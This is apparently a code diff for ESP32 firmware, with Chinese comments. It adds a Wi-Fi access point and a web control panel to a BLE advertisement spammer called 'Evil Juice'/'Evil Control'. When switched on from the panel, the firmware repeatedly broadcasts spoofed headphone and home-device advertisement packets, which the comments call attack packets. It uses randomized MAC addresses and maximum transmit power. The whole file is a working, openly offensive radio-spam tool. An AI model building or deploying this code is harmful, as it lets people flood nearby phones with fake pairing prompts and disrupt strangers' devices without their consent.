@@ -6,7 +6,22 @@
 #include "esp_log.h"
 #include "nvs_flash.h"
 #include "esp_random.h"
+#include "esp_wifi.h"
+#include "esp_mac.h"
+#include "esp_http_server.h"
+#include "led_strip.h"
+
+// 必须包含 esp_bt.h 以操作 Controller
 #include "esp_bt.h"
+
+// --- 兼容性宏定义 (防止找不到定义报错) ---
+#ifndef ESP_BLE_PWR_TYPE_ADV
+#define ESP_BLE_PWR_TYPE_ADV 0 
+#endif
+#ifndef ESP_PWR_LVL_P9
+#define ESP_PWR_LVL_P9 7
+#endif
+// ---------------------------------------
 
 // NimBLE Stack
 #include "host/ble_hs.h"
@@ -15,134 +30,252 @@
 #include "nimble/nimble_port.h"
 #include "nimble/nimble_port_freertos.h"
 
-// 引入数据
+// 引入攻击数据包
 #include "devices.h"
 
-static const char *TAG = "EVIL_JUICE";
+static const char *TAG = "EVIL_CONTROL";
 
-// 攻击间隔 (Arduino源码是 delayMilliseconds = 50-100)
-#define SPAM_INTERVAL_MS 100
+// ================= 配置区域 =================
+#define WIFI_SSID      "Evil-Control"
+#define WIFI_PASS      "" // 空密码开放网络
+#define MAX_STA_CONN   4
+#define LED_GPIO       48 // S3 DevKitC-1 默认引脚
+#define ATTACK_DELAY   150 // 给Wi-Fi留出呼吸时间(ms)
+// ===========================================
 
-// 生成随机静态 MAC 地址 (最高两位必须是 11)
-void set_random_mac(void) {
-    uint8_t addr[6];
-    esp_fill_random(addr, 6);
-    addr[5] |= 0xC0; // Static Random Address requirements
-    
-    int rc = ble_hs_id_set_rnd(addr);
-    if (rc != 0) {
-        ESP_LOGE(TAG, "Failed to set random address: %d", rc);
+static volatile bool is_attacking = false;
+static led_strip_handle_t led_strip;
+
+// --- LED 控制 ---
+void set_led_color(uint8_t r, uint8_t g, uint8_t b) {
+    if (led_strip) {
+        led_strip_set_pixel(led_strip, 0, r, g, b);
+        led_strip_refresh(led_strip);
     }
 }
 
-// 核心轰炸逻辑
+void configure_led(void) {
+    led_strip_config_t strip_config = {
+        .strip_gpio_num = LED_GPIO,
+        .max_leds = 1, 
+    };
+    led_strip_rmt_config_t rmt_config = {
+        .resolution_hz = 10 * 1000 * 1000, 
+        .flags.with_dma = false,
+    };
+    ESP_ERROR_CHECK(led_strip_new_rmt_device(&strip_config, &rmt_config, &led_strip));
+    led_strip_clear(led_strip);
+}
+
+// --- BLE 核心逻辑 ---
+void set_random_mac(void) {
+    uint8_t addr[6];
+    esp_fill_random(addr, 6);
+    addr[5] |= 0xC0; 
+    ble_hs_id_set_rnd(addr);
+}
+
 void perform_advertising_cycle(void) {
     struct ble_gap_adv_params adv_params;
-    int rc;
-
-    // 1. 设置随机 MAC
-    set_random_mac();
-
-    // 2. 随机选择设备数据
-    // 0 = long (Headphones), 1 = short (Home devices)
     int device_type = esp_random() % 2;
-    
     const uint8_t *payload_data;
     size_t payload_len;
 
     if (device_type == 0) {
-        // Headphones (31 bytes)
-        int idx = esp_random() % DEVICES_COUNT;
-        payload_data = DEVICES[idx];
+        payload_data = DEVICES[esp_random() % DEVICES_COUNT];
         payload_len = 31;
     } else {
-        // Home Devices (23 bytes)
-        int idx = esp_random() % SHORT_DEVICES_COUNT;
-        payload_data = SHORT_DEVICES[idx];
+        payload_data = SHORT_DEVICES[esp_random() % SHORT_DEVICES_COUNT];
         payload_len = 23;
     }
 
-    // 3. 设置广播载荷 (Raw Data)
-    rc = ble_gap_adv_set_data(payload_data, payload_len);
-    if (rc != 0) {
-        ESP_LOGE(TAG, "Set data failed: %d", rc);
-        return;
-    }
+    set_random_mac();
+    ble_gap_adv_set_data(payload_data, payload_len);
 
-    // 4. 随机选择广播类型 (模仿 Arduino 源码逻辑)
-    /*
-       0 = ADV_TYPE_IND (Connectable) -> NimBLE: CONN_MODE_UND
-       1 = ADV_TYPE_SCAN_IND (Scannable) -> NimBLE: CONN_MODE_NON + DISC_GEN
-       2 = ADV_TYPE_NONCONN_IND (Non-Conn) -> NimBLE: CONN_MODE_NON + DISC_NON
-    */
     memset(&adv_params, 0, sizeof(adv_params));
-    int type_choice = esp_random() % 3;
-
-    if (type_choice == 0) {
-        adv_params.conn_mode = BLE_GAP_CONN_MODE_UND;
-        adv_params.disc_mode = BLE_GAP_DISC_MODE_GEN;
-    } else if (type_choice == 1) {
-        // Scannable, Non-Connectable
-        adv_params.conn_mode = BLE_GAP_CONN_MODE_NON;
-        adv_params.disc_mode = BLE_GAP_DISC_MODE_GEN;
-    } else {
-        // Non-Connectable, Non-Scannable
-        adv_params.conn_mode = BLE_GAP_CONN_MODE_NON;
-        adv_params.disc_mode = BLE_GAP_DISC_MODE_NON;
-    }
-
-    // 设置广播间隔 (Apple 推荐 20ms 以最大化被发现概率)
-    // 32 * 0.625ms = 20ms
-    adv_params.itvl_min = 32;
+    adv_params.conn_mode = BLE_GAP_CONN_MODE_NON;
+    adv_params.disc_mode = BLE_GAP_DISC_MODE_GEN;
+    adv_params.itvl_min = 32; 
     adv_params.itvl_max = 32;
 
-    // 5. 启动广播
-    // 使用 BLE_OWN_ADDR_RANDOM (我们在上面设置了随机MAC)
-    rc = ble_gap_adv_start(BLE_OWN_ADDR_RANDOM, NULL, BLE_HS_FOREVER, 
-                           &adv_params, NULL, NULL);
-    
-    if (rc == 0) {
-        // ESP_LOGI(TAG, "Spamming... Type: %d, Len: %d", device_type, payload_len);
-    } else {
-        ESP_LOGE(TAG, "Start adv failed: %d", rc);
+    ble_gap_adv_start(BLE_OWN_ADDR_RANDOM, NULL, BLE_HS_FOREVER, &adv_params, NULL, NULL);
+}
+
+// --- HTTP 服务器 (修复版) ---
+
+// 这里为了防止编译器报错，我将 HTML 每一行都严格对齐了引号
+const char *HTML_PAGE = 
+"<!DOCTYPE html>"
+"<html lang='en'>"
+"<head>"
+"<meta charset='UTF-8'>"
+"<meta name='viewport' content='width=device-width, initial-scale=1.0, user-scalable=no'>"
+"<title>Evil Controller</title>"
+"<style>"
+    "body { background-color: #121212; color: #ffffff; font-family: sans-serif; margin: 0; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; }"
+    ".container { text-align: center; width: 90%; max-width: 400px; }"
+    "h1 { font-weight: 300; letter-spacing: 2px; margin-bottom: 10px; color: #ccc; }"
+    "#status-text { font-size: 14px; color: #666; margin-bottom: 30px; font-weight: bold; text-transform: uppercase; letter-spacing: 1px; }"
+    ".btn { display: block; width: 100%; padding: 25px; margin: 15px 0; border: none; border-radius: 16px; font-size: 20px; font-weight: 600; cursor: pointer; transition: all 0.2s ease; box-shadow: 0 4px 15px rgba(0,0,0,0.3); -webkit-tap-highlight-color: transparent; }"
+    ".btn:active { transform: scale(0.96); }"
+    ".btn-on { background: linear-gradient(135deg, #00b09b, #96c93d); color: white; }"
+    ".btn-off { background: linear-gradient(135deg, #8e44ad, #c0392b); color: white; }"
+    ".indicator { height: 10px; width: 10px; background-color: #444; border-radius: 50%; display: inline-block; margin-right: 8px; }"
+    ".active .indicator { background-color: #00ff00; box-shadow: 0 0 10px #00ff00; }"
+"</style>"
+"</head>"
+"<body>"
+    "<div class='container'>"
+        "<h1>EVIL CONTROL</h1>"
+        "<div id='status-badge'><span class='indicator'></span><span id='status-text'>CONNECTING...</span></div>"
+        "<button class='btn btn-on' onclick=\"sendCommand('on')\">ACTIVATE</button>"
+        "<button class='btn btn-off' onclick=\"sendCommand('off')\">STANDBY</button>"
+    "</div>"
+    "<script>"
+        "function updateUI(is_active) {"
+            "const text = document.getElementById('status-text');"
+            "const badge = document.getElementById('status-badge');"
+            "if(is_active) {"
+                "text.innerText = 'SYSTEM ACTIVE';"
+                "text.style.color = '#00ff00';"
+                "badge.classList.add('active');"
+            "} else {"
+                "text.innerText = 'SYSTEM STANDBY';"
+                "text.style.color = '#9b59b6';"
+                "badge.classList.remove('active');"
+            "}"
+        "}"
+        "function sendCommand(cmd) {"
+            "fetch('/' + cmd).then(res => {"
+                "if(res.ok) updateUI(cmd === 'on');"
+            "}).catch(e => alert('Connection Lost'));"
+        "}"
+        "window.onload = function() {"
+            "fetch('/status').then(res => res.text()).then(state => {"
+                "updateUI(state === '1');"
+            "});"
+        "};"
+    "</script>"
+"</body>"
+"</html>";
+
+esp_err_t root_handler(httpd_req_t *req) {
+    httpd_resp_send(req, HTML_PAGE, HTTPD_RESP_USE_STRLEN);
+    return ESP_OK;
+}
+
+esp_err_t status_handler(httpd_req_t *req) {
+    const char *resp = is_attacking ? "1" : "0";
+    httpd_resp_send(req, resp, HTTPD_RESP_USE_STRLEN);
+    return ESP_OK;
+}
+
+esp_err_t on_handler(httpd_req_t *req) {
+    is_attacking = true;
+    set_led_color(0, 25, 0); // 绿灯
+    ESP_LOGW(TAG, "CMD: ACTIVATE");
+    httpd_resp_send(req, "OK", HTTPD_RESP_USE_STRLEN);
+    return ESP_OK;
+}
+
+esp_err_t off_handler(httpd_req_t *req) {
+    is_attacking = false;
+    set_led_color(15, 0, 15); // 紫灯
+    ESP_LOGW(TAG, "CMD: STANDBY");
+    httpd_resp_send(req, "OK", HTTPD_RESP_USE_STRLEN);
+    return ESP_OK;
+}
+
+void start_webserver(void) {
+    httpd_config_t config = HTTPD_DEFAULT_CONFIG();
+    config.lru_purge_enable = true; 
+    httpd_handle_t server = NULL;
+
+    if (httpd_start(&server, &config) == ESP_OK) {
+        httpd_uri_t uri_root = { .uri = "/", .method = HTTP_GET, .handler = root_handler, .user_ctx = NULL };
+        httpd_uri_t uri_status = { .uri = "/status", .method = HTTP_GET, .handler = status_handler, .user_ctx = NULL };
+        httpd_uri_t uri_on = { .uri = "/on", .method = HTTP_GET, .handler = on_handler, .user_ctx = NULL };
+        httpd_uri_t uri_off = { .uri = "/off", .method = HTTP_GET, .handler = off_handler, .user_ctx = NULL };
+        
+        httpd_register_uri_handler(server, &uri_root);
+        httpd_register_uri_handler(server, &uri_status);
+        httpd_register_uri_handler(server, &uri_on);
+        httpd_register_uri_handler(server, &uri_off);
+        ESP_LOGI(TAG, "UI Server running on port 80");
     }
 }
 
-// 主轰炸任务
+// --- Wi-Fi 初始化 ---
+void wifi_init_softap(void) {
+    esp_netif_init();
+    esp_event_loop_create_default();
+    esp_netif_create_default_wifi_ap();
+    wifi_init_config_t cfg = WIFI_INIT_CONFIG_DEFAULT();
+    esp_wifi_init(&cfg);
+
+    wifi_config_t wifi_config = {
+        .ap = {
+            .ssid = WIFI_SSID,
+            .ssid_len = strlen(WIFI_SSID),
+            .channel = 6, 
+            .password = WIFI_PASS,
+            .max_connection = MAX_STA_CONN,
+            .authmode = WIFI_AUTH_OPEN,
+        },
+    };
+    if (strlen(WIFI_PASS) > 0) wifi_config.ap.authmode = WIFI_AUTH_WPA_WPA2_PSK;
+
+    esp_wifi_set_mode(WIFI_MODE_AP);
+    esp_wifi_set_config(WIFI_IF_AP, &wifi_config);
+    esp_wifi_start();
+    ESP_LOGI(TAG, "AP Started: %s", WIFI_SSID);
+}
+
+// --- 核心任务 ---
 void juice_task(void *param) {
-    ESP_LOGI(TAG, "Evil Juice Task Started");
-    
-    // 设置发射功率到最大 (P9 = +9dBm)
-    // ESP32-S3 default is usually P9 (max)
+    // 设置最大功率
     esp_ble_tx_power_set(ESP_BLE_PWR_TYPE_ADV, ESP_PWR_LVL_P9);
 
     while (1) {
-        // 停止之前的广播
-        ble_gap_adv_stop();
-        
-        // 执行一轮新的广播
-        perform_advertising_cycle();
-        
-        // 延时 (Arduino delayMilliseconds)
-        vTaskDelay(pdMS_TO_TICKS(SPAM_INTERVAL_MS));
+        if (is_attacking) {
+            ble_gap_adv_stop();
+            perform_advertising_cycle();
+            vTaskDelay(pdMS_TO_TICKS(ATTACK_DELAY));
+        } else {
+            if (ble_gap_adv_stop() == 0) {
+            }
+            vTaskDelay(pdMS_TO_TICKS(500));
+        }
     }
 }
 
-// NimBLE 初始化回调
+// NimBLE 任务
 void ble_host_task(void *param) {
     nimble_port_run();
     nimble_port_freertos_deinit();
 }
-void on_sync(void) {
-    // 协议栈就绪后，什么都不用做，juice_task 会接管
-}
+void on_sync(void) {}
 
 void app_main(void) {
-    nvs_flash_init();
+    esp_err_t ret = nvs_flash_init();
+    if (ret == ESP_ERR_NVS_NO_FREE_PAGES || ret == ESP_ERR_NVS_NEW_VERSION_FOUND) {
+        ESP_ERROR_CHECK(nvs_flash_erase());
+        nvs_flash_init();
+    }
+
+    // 1. 初始化
+    configure_led();
+    set_led_color(15, 0, 15); // Standby Purple
+
+    // 2. 网络
+    wifi_init_softap();
+    start_webserver();
+
+    // 3. 蓝牙
     nimble_port_init();
     ble_hs_cfg.sync_cb = on_sync;
     nimble_port_freertos_init(ble_host_task);
     
-    // 启动轰炸线程
+    // 4. 任务
     xTaskCreate(juice_task, "juice", 4096, NULL, 5, NULL);
 }
